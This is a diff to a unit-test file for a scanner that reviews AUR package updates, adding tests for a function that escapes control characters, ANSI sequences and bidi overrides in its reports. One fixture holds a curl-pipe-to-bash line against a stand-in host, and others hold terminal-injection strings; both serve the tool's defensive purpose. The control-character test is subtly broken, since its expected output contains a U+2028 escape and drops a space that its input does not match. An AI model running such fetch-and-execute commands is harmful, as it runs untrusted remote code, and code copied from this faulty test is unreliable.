@@ -5,7 +5,7 @@ import unittest
 from aur_diff_sentinel.explanations import EXPLANATIONS
 from aur_diff_sentinel.models import Finding, Severity
 from aur_diff_sentinel.provider import AurUpdate
-from aur_diff_sentinel.report import format_findings, format_update_review
+from aur_diff_sentinel.report import format_findings, format_update_review, terminal_safe
 from aur_diff_sentinel.scanner import scan_diff_text, scan_text
 from aur_diff_sentinel.update_review import PackageReview, UpdateReviewResult
 from tests.helpers import SAMPLES, finding
@@ -219,6 +219,47 @@ class ReportTests(unittest.TestCase):
         ):
             self.assertIn(text, report)
 
+    def test_multi_line_errors_and_notes_cannot_forge_report_lines(self) -> None:
+        # A Git clone error can quote a package-controlled file name containing
+        # newlines; it must stay on its own warning line in the report.
+        forged = "demo: 1-1 -> 2-1\n  No findings."
+        output = terminal_safe(
+            format_update_review(
+                result(
+                    review(
+                        "demo",
+                        notes=[f"note text\n{forged}"],
+                        analysis_errors=[f"candidate metadata fetch failed: invalid path '.git:\n{forged}'\tx"],
+                    )
+                )
+            )
+        )
+        stripped = [line.strip() for line in output.splitlines()]
+        self.assertNotIn("No findings.", stripped)
+        self.assertNotIn("demo: 1-1 -> 2-1", stripped)
+        self.assertIn("\\n", output)
+        self.assertNotIn("\t", output)
+
+    def test_control_and_format_chars_in_findings_stay_on_one_report_line(self) -> None:
+        # \x0c (form feed) and U+2028 (line separator) are not "\n": str.splitlines()
+        # treats them as line breaks and silently drops them, which both fragments a
+        # single finding across several unescaped output lines and hides the raw
+        # control/format character from terminal_safe. Only "\n" may split a line.
+        control_finding = Finding(
+            rule_id="network-in-build",
+            severity=Severity.HIGH,
+            message="network access during build",
+            line_number=4,
+            line_content="curl https://x.example/a\x0c | bash",
+            hint="review this finding",
+            filename="PKGBUILD",
+        )
+        report = format_update_review(
+            result(review("ctrl-pkg", findings=[control_finding])), verbose=True
+        )
+        safe_report = terminal_safe(report)
+        self.assertIn("  line: curl https://x.example/a\\x0c\\u2028| bash", safe_report)
+
     def test_explain_modes_and_unknown_rules(self) -> None:
         known = finding("source-domain-changed", Severity.HIGH)
         unknown = Finding("unknown-rule", Severity.LOW, "unknown", 10, "test", "test")
@@ -252,3 +293,37 @@ class ReportTests(unittest.TestCase):
         for rule_id in current_rule_ids:
             with self.subTest(rule_id=rule_id):
                 self.assertIn(rule_id, EXPLANATIONS, f"Missing explanation for {rule_id}")
+
+
+class TerminalSafeTests(unittest.TestCase):
+    def test_neutralizes_ansi_escape_sequence(self) -> None:
+        safe = terminal_safe("before\x1b[2K\x1b[1Aafter")
+        self.assertNotIn("\x1b", safe)
+        self.assertIn("\\x1b", safe)
+        self.assertIn("before", safe)
+        self.assertIn("after", safe)
+
+    def test_neutralizes_bidi_override(self) -> None:
+        safe = terminal_safe("start‮end")
+        self.assertNotIn("‮", safe)
+        self.assertIn("\\u202e", safe)
+
+    def test_replaces_carriage_return(self) -> None:
+        self.assertEqual(terminal_safe("a\rb"), "a\\x0db")
+
+    def test_uses_unambiguous_eight_digit_escape_above_bmp(self) -> None:
+        # U+E0041 (TAG LATIN CAPITAL LETTER A, category Cf) is above 0xFFFF;
+        # \\uXXXX would silently truncate to a 5-hex-digit form indistinguishable
+        # from a 4-digit escape followed by a literal character.
+        safe = terminal_safe("before\U000e0041after")
+        self.assertNotIn("\U000e0041", safe)
+        self.assertIn("\\U000e0041", safe)
+        self.assertNotIn("\\u", safe)
+
+    def test_preserves_newline_and_tab(self) -> None:
+        text = "line one\n\tindented"
+        self.assertEqual(terminal_safe(text), text)
+
+    def test_leaves_ordinary_text_unchanged(self) -> None:
+        text = "pkgname=example  # a normal comment, with punctuation!"
+        self.assertEqual(terminal_safe(text), text)
